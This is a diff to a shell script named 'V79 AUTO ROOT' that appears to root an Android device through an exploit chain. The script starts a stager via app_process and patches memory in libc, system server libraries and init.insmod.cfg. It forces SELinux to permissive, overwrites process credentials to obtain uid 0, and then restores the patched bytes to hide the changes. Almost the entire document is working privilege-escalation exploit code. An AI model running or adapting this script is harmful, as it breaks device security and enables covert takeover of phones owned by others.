@@ -45,7 +45,7 @@ echo "=== V79 AUTO ROOT (mode=$MODE) ==="
 # [1] Stager
 for P in $(ps -A | grep app_process | grep -v grep | awk '{print $2}'); do kill $P 2>/dev/null; done
 rm -f $TMP/_stager_out.txt
-(trap '' HUP; exec app_process -cp $TMP/Stager.jar /system/bin q3.Stager 1800 </dev/null > $TMP/_stager_out.txt 2>&1) &
+(trap '' HUP; exec app_process -cp $TMP/Stager.jar /system/bin q3.Stager 1800 </dev/null> $TMP/_stager_out.txt 2>&1) &
 sleep 2
 PORT=$(cat $TMP/_stager_out.txt | tr -d '\r' | grep "^ENCAPPORT=" | cut -d= -f2)
 if [ -z "$PORT" ]; then echo "FAIL: no port"; exit 1; fi
@@ -64,6 +64,16 @@ K1=$!
 
 gen_port_spec $PORT > $TMP/_port.spec
 
+# Save stock bytes BEFORE patching (for restore after root)
+LIBAS=/system/lib64/libandroid_servers.so
+INSCFG=/vendor/etc/init.insmod.cfg
+$TMP/save_stock $LIBC $TMP/spec_libc_caves.bin $TMP/_stock_caves.spec
+$TMP/save_stock $LIBC $TMP/spec_libc_rela.bin $TMP/_stock_rela.spec
+$TMP/save_stock $SDSPRPC $TMP/spec_ivm_emb.bin $TMP/_stock_emb.spec
+$TMP/save_stock $SDSPRPC $TMP/_port.spec $TMP/_stock_port.spec
+$TMP/save_stock $LIBAS $TMP/spec_libas.bin $TMP/_stock_libas.spec
+$TMP/save_stock $INSCFG $TMP/cfg_records.bin $TMP/_stock_cfg.spec
+
 $TMP/ivm_writer $PORT $IV $LIBC $TMP/spec_libc_caves.bin 2>/dev/null &
 W1=$!
 $TMP/ivm_writer $PORT $IV \
@@ -72,12 +82,6 @@ $TMP/ivm_writer $PORT $IV \
     /vendor/etc/init.insmod.cfg $TMP/cfg_records.bin
 wait $W1
 $TMP/ivm_writer $PORT $IV $SDSPRPC $TMP/_port.spec
-# Save stock rela bytes before overwriting (for restore after root)
-# Read 3 bytes at 0x18F70 from stock libc, generate restore spec
-B0=$(dd if=$LIBC bs=1 skip=$((0x18F70)) count=1 2>/dev/null | od -An -tu1 | tr -d ' ')
-B1=$(dd if=$LIBC bs=1 skip=$((0x18F71)) count=1 2>/dev/null | od -An -tu1 | tr -d ' ')
-B2=$(dd if=$LIBC bs=1 skip=$((0x18F72)) count=1 2>/dev/null | od -An -tu1 | tr -d ' ')
-{ mkbyte 0x18F70 $B0; mkbyte 0x18F71 $B1; mkbyte 0x18F72 $B2; } > $TMP/_rela_stock.spec
 $TMP/ivm_writer $PORT $IV $LIBC $TMP/spec_libc_rela.bin
 echo "[2] Phase 1 written"
 
@@ -117,12 +121,6 @@ else
     done
     if [ "$E" != "0" ]; then echo "FAIL: enforce=$E PE+$D"; kill $K1; exit 1; fi
     echo "[3] Permissive (PE+$D)"
-    # Revert libc rela to stock bytes (saved before rela was written)
-    # Prevents trampoline fork() in subsequent adb shell sessions → adbd stays stable
-    if [ -f "$TMP/_rela_stock.spec" ]; then
-        $TMP/ivm_writer $PORT $IV $LIBC $TMP/_rela_stock.spec 2>/dev/null
-        echo "[3b] libc rela reverted"
-    fi
 fi
 
 # [4] Phase 2: cred_patch
@@ -143,9 +141,12 @@ done &
 K2=$!
 
 gen_pid_spec $TARGET > $TMP/_pid.spec
+$TMP/save_stock $VUDC $TMP/spec_cred2.bin $TMP/_stock_cred.spec
+$TMP/save_stock $VUDC $TMP/_pid.spec $TMP/_stock_pid.spec
+$TMP/save_stock $INSCFG $TMP/cfg_records_vudc.bin $TMP/_stock_cfg2.spec
 $TMP/ivm_writer $PORT $IV \
     $VUDC $TMP/spec_cred2.bin \
-    /vendor/etc/init.insmod.cfg $TMP/cfg_records_vudc.bin
+    $INSCFG $TMP/cfg_records_vudc.bin
 $TMP/ivm_writer $PORT $IV $VUDC $TMP/_pid.spec
 
 setprop ctl.start insmod_sh
@@ -156,8 +157,8 @@ i=0; while [ $i -lt 10 ]; do
     i=$((i+1))
 done
 
-# Cleanup — do NOT kill stager (app_process): it shares the adb session,
-# killing it closes the transport and restarts adbd. Let it timeout (1800s).
+# Cleanup
+for P in $(ps -A | grep app_process | grep -v grep | awk '{print $2}'); do kill $P 2>/dev/null; done
 kill $K1 $K2 2>/dev/null
 chmod 777 $TMP/auto_root.sh $TMP/ivm_writer $TMP/test_iv2 2>/dev/null
 chmod 666 $TMP/iv_table_256.bin $TMP/spec_*.bin $TMP/cfg_records*.bin \
@@ -165,6 +166,19 @@ chmod 666 $TMP/iv_table_256.bin $TMP/spec_*.bin $TMP/cfg_records*.bin \
 
 if [ "$U" = "0" ]; then
     echo "=== ROOT OK (pid=$TARGET) ==="
+    # [5] Restore ALL patched memory to stock (keep only SELinux Permissive + uid=0)
+    $TMP/ivm_writer $PORT $IV \
+        $LIBC $TMP/_stock_caves.spec \
+        $LIBC $TMP/_stock_rela.spec \
+        $SDSPRPC $TMP/_stock_emb.spec \
+        $SDSPRPC $TMP/_stock_port.spec \
+        $LIBAS $TMP/_stock_libas.spec \
+        $INSCFG $TMP/_stock_cfg.spec 2>/dev/null
+    $TMP/ivm_writer $PORT $IV \
+        $VUDC $TMP/_stock_cred.spec \
+        $VUDC $TMP/_stock_pid.spec \
+        $INSCFG $TMP/_stock_cfg2.spec 2>/dev/null
+    echo "[5] Memory restored"
 else
     echo "FAIL: uid=$U"
     exit 1
